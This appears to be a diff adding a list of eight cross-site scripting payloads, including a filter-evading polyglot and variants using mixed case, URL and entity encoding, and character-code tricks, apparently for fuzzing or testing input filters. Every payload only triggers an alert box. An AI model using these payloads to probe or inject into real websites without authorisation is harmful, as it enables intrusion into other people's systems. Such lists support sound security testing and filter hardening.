@@ -1,0 +1,8 @@
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+'"--></style></script><svg onload=alert(1)>
+<script>alert(String.fromCharCode(88,83,83))</script>
+%3cscript%3ealert(1)%3c%2fscript%3e
+&lt;script&gt;alert(1)&lt;/script&gt;
+<ScRiPt>alert(1)</sCrIpT>
+<script\x20type="text/javascript">alert(1)</script>
+<IMG SRC=JaVaScRiPt:alert('XSS')>
